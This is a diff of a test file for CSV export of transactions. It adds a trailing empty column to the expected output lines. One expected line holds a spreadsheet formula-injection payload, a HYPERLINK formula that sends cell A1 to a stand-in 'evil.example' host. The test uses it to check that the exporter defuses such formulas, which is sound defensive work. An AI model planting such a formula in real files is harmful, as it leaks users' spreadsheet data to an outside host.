@@ -176,7 +176,7 @@ describe('Reports > Transactions as CSV', () => {
     const [first, second] = csv.split('\r\n').slice(1)
     expect(first).toContain(',100,"","","",5800,"PHP","",-5800,"",""')
     // No toAmount and no baseAmount: nothing between the commas, as before.
-    expect(second).toMatch(/,5,"","","",,"","",,"",""$/)
+    expect(second).toMatch(/,5,"","","",,"","",,"","",""$/)
   })
 
   it('reads back as the same descriptions, apostrophe off', () => {
@@ -295,7 +295,7 @@ describe('desktop Transactions > Export CSV', () => {
   it('writes the amounts as bare numbers, so a negative one stays one', () => {
     const text = run(rows)
     const line = text.split('\r\n')[1]
-    expect(line).toMatch(/,-100,"PHP",-100$/)
+    expect(line).toMatch(/,-100,"PHP",-100,""$/)
     const { data } = Papa.parse<Record<string, string>>(text, { header: true, skipEmptyLines: true })
     expect(data.map(r => Number(r.Amount))).toEqual(rows.map(r => -r.amount))
   })
@@ -303,7 +303,7 @@ describe('desktop Transactions > Export CSV', () => {
   it('quotes every text cell', () => {
     const line = run(rows.slice(0, 1)).split('\r\n')[1]
     expect(line).toBe(
-      '"2026-09-10","12:30 PM","expense","\'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")","Food","Cash","","",-100,"PHP",-100',
+      '"2026-09-10","12:30 PM","expense","\'=HYPERLINK(""http://evil.example/?x=""&A1,""Click"")","Food","Cash","","",-100,"PHP",-100,""',
     )
   })
 })
